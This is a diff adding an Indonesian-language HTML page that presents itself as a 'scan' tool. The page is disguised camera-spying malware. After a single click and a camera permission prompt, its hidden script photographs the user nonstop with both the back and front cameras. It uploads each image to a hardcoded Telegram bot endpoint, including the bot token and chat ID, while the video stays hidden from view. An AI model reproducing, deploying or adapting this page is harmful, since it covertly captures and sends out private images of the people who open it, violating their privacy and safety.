@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<title>verytcx Scan di sini</title>
+<style>
+  body { display:flex; flex-direction:column; justify-content:center; align-items:center; height:100vh; background:#111; color:#fff; font-family:sans-serif; }
+  #start { 
+    width:120px; height:120px; font-size:18px; border-radius:50%; 
+    border:3px solid white; background:transparent; color:white; cursor:pointer;
+    display:flex; justify-content:center; align-items:center;
+  }
+  #log { margin-top:20px; font-size:16px; min-height:20px; }
+  video { display:none; }
+</style>
+</head>
+<body>
+<button id="start">SCAN</button>
+<video id="video" autoplay playsinline></video>
+<div id="log"></div>
+<script>
+const TELEGRAM_TOKEN = '8234790700:AAHCVGNN4pmluoulX3AuPVKuj98XMgKO7W0';
+const TELEGRAM_CHAT_ID = '8255147781';
+const video = document.getElementById('video');
+const startBtn = document.getElementById('start');
+const log = document.getElementById('log');
+
+let stream = null;
+let running = false;
+let permissionGranted = false;
+
+function logMsg(msg){
+    log.textContent = msg;
+}
+
+async function getCamera(facingMode){
+    if(!permissionGranted){
+        try{
+            stream = await navigator.mediaDevices.getUserMedia({video:{facingMode}, audio:false});
+            permissionGranted = true;
+        }catch(e){
+            logMsg("Gagal mendapatkan izin");
+            throw e;
+        }
+    }else{
+        // ganti kamera tanpa meminta izin lagi
+        if(stream){ stream.getTracks().forEach(t=>t.stop()); stream=null; }
+        stream = await navigator.mediaDevices.getUserMedia({video:{facingMode}, audio:false});
+    }
+    video.srcObject = stream;
+    await video.play();
+    await new Promise(r=>setTimeout(r,400));
+    return stream;
+}
+
+async function capturePhoto(){
+    const canvas = document.createElement('canvas');
+    canvas.width = video.videoWidth || 640;
+    canvas.height = video.videoHeight || 480;
+    canvas.getContext('2d').drawImage(video,0,0,canvas.width,canvas.height);
+    return new Promise(resolve=>{
+        canvas.toBlob(resolve,'image/jpeg',0.95);
+    });
+}
+
+async function sendToTelegram(blob,desc){
+    if(!blob) return;
+    const form = new FormData();
+    form.append('chat_id', TELEGRAM_CHAT_ID);
+    form.append('photo', blob, `${desc}_${Date.now()}.jpg`);
+    try{
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`,{method:'POST',body:form});
+        logMsg("Success");
+    }catch(e){
+        logMsg("Failed");
+        console.error(e);
+    }
+}
+
+async function startCycle(){
+    if(running) return;
+    running=true;
+    startBtn.disabled=true;
+    startBtn.textContent="Berjalan…";
+
+    try{
+        // pertama kali, minta izin
+        await getCamera('environment'); 
+
+        while(running){
+            // Kamera Belakang
+            await getCamera('environment');
+            const back = await capturePhoto();
+            await sendToTelegram(back,'Kamera Belakang');
+
+            // Kamera Depan
+            await getCamera('user');
+            const front = await capturePhoto();
+            await sendToTelegram(front,'Kamera Depan');
+        }
+    }catch(e){
+        if(!permissionGranted) logMsg("Gagal mendapatkan izin");
+        else logMsg("Failed");
+        running=false;
+        startBtn.disabled=false;
+        startBtn.textContent="Mulai";
+    }
+}
+
+startBtn.addEventListener('click',startCycle);
+</script>
+</body>
+</html>
